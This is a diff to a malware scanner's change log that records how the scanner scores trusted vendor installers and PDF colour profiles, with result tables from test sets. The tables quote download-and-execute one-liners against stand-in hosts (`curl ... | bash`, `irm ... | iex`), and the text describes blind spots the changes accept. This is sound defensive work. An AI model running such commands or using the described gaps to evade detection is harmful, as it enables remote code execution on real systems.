@@ -3138,6 +3138,7 @@ exclude folders from it (`High` 65; `Critical` 100 for `Set-ExchAVExclusions.ps1
 off User Account Control and one clears the event logs (`Medium` 40), six register a task or a
 start-up entry (`Medium` 25). A list of trusted addresses would lower some of them, and is left
 out on purpose: a script can name a trusted address and fetch from another one.
+(CR-61 lowers three of them without that risk: it takes out the whole command, not the address.)
 
 | Check | Result |
 |---|---|
@@ -3444,3 +3445,46 @@ shapes with 1.2 million characters, where it was 2.3 s. The time limit of a scan
 
 Alerts do not change: none was sent for `Low` before. The result schema is the same, and `is_malicious`
 is still true for every verdict above `Clean`. A document that starts a macro by itself stays `Low`.
+
+### CR-61: well-known programs from their makers
+
+| | Before (`548403f`) | With this change |
+|---|---|---|
+| ten versions of the npm package `claude-mem` | `Critical` 85 | `Low` 20 |
+| 867 ordinary archives | `Clean` 789, `Low` 57, `Medium` 9, `High` 1, `Critical` 11 | `Clean` 789, `Low` 67, `Medium` 9, `High` 1, `Critical` 1; none rose |
+| 2,884 ordinary Windows scripts | `Clean` 2,465, `Low` 392, `Medium` 8, `High` 18, `Critical` 1 | `Clean` 2,464, `Low` 396, `Medium` 8, `High` 15, `Critical` 1; three rose from `Clean` to `Low`: they fetch a text from an address without `http://` |
+| 14 ways to run an official installer, as the makers and ordinary programs write them | 7 `High` 65, 7 `Low` 20 | no finding |
+| 18 that only look like it: another path or port, a name in front of the server, plain http, a proxy, certificates not checked | 15 `High` 65, 3 `Low` 20 | `High` 65 |
+| 15 ways to run a download whose address has no `http://` in front: `irm example.test/a \| iex`, `curl example.test/a \| cmd`, `curl 203.0.113.9/a \| bash` | 6 `Low` 20, 8 `Clean` 0, 1 `High` 65 | `High` 65 |
+| a Node.js program: `exec("curl http://203.0.113.9/a \| bash")` | `Low` 20 | `High` 65 |
+| 726 imitations and harmless counterparts (scripts, files, documents, shortcuts, archives) | | one changed: the harmless shortcut that installs Chocolatey, `High` 65 to `Clean` |
+
+The list has 17 places. Each was read on the maker's own page on 2026-12-23; Chocolatey's older address
+without `community.` is on it too, because ordinary scripts still use it. Not on it: addresses that
+somebody else can fill, such as a release page of any repository. What stands before and after the
+command is judged as before, so a script that installs bun and then deletes the backups keeps its points.
+
+**The price.** An attack that uses nothing but such an installer, for example Chocolatey to get Python,
+has no finding for that line. The makers' servers are believed.
+
+### CR-62: pictures in PDF files
+
+| | Before (`548403f`) | With this change |
+|---|---|---|
+| Apple's `Stop.pdf` and `Beginning.pdf`, written by Mac OS X 10.6 | `High` 70, encrypted | `Clean` 0 |
+| Apple's `cursor.pdf` and `Watermark_bullet_default.pdf` | `Medium` 40, acts by itself | `Clean` 0 |
+| a package of Adobe AIR (a test file of Homebrew) | `High` 70, encrypted | `Clean` 0; `partial`, because its content is not opened |
+| 15,890 ordinary files, with CR-59 to CR-62 | `Clean` 15,350, `Low` 519, `Medium` 13, `High` 8 | `Clean` 15,457, `Low` 417, `Medium` 11, `High` 5; none rose |
+
+Of 500 ordinary PDF files two have a stream with a wrong checksum, and it is the same colour profile in
+both. A profile counts as whole when it is at most 8 KB long, its data read to their end, and its length
+and the list of its parts are right. Every other stream with a wrong checksum still counts as damaged,
+because a small encrypted chunk can leave data that read to their end.
+
+The last step of CR-61, the addresses without `http://`, came after the scan of all 15,890 files; the 310
+of them that name curl, wget or a download command of PowerShell were scanned again: no change.
+
+**The price.** When a chunk hits such a profile and nothing else in the file, it goes unseen: in 7 to 43
+of 100 cases for 16 bytes, in 2 to 11 for 64 bytes, in less than 1 for 256 bytes (1,500 tries each). An
+encryptor that takes small pieces takes them all over the file; that is seen as often as before, which is
+seldom in pictures as small as these (1,875 bytes: 26 of 60 with every second 64 bytes, none with 16 or 256).
